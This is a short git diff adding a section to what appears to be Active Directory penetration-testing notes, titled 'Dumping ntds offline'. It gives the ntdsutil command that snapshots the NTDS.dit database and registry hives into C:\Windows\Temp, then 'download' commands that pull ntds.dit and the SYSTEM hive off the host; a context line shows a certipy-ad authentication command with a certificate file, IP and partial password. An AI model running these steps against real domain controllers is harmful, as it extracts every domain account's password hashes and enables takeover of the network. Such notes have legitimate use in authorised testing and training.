@@ -968,6 +968,27 @@ certipy-ad auth -pfx 9ojCu7WS.pfx -dc-ip 10.1.122.209  -debug -password 'CHZgvcT
 
 ----------------
 
+### Dumping ntds offline
+
+-----------------
+
+- Run this ntdsutil,NTDSUtil.exe is a diagnostic tool available as part of Active Directory. It has the ability to save a snapshot of the Active Directory data. Running the following command will copy the NTDS.dit database and the SYSTEM and SECURITY hives to C:\Windows\Temp.-:
+
+```cmd
+ntdsutil "activate instance ntds" "ifm" "create full C:\Windows\Temp\NTDS" quit quit
+```
+
+<img width="1337" height="646" alt="image" src="https://github.com/user-attachments/assets/7d9a9997-0328-411f-9312-919ec86464ae" />
+
+- Next-:
+
+```cmd
+download 'C:\Windows\Temp\NTDS\Active Directory\ntds.dit'
+download 'C:\Users\ATHENA\Documents\NTDS\registry\SYSTEM'
+```
+-------------------
+
+
 
 
 
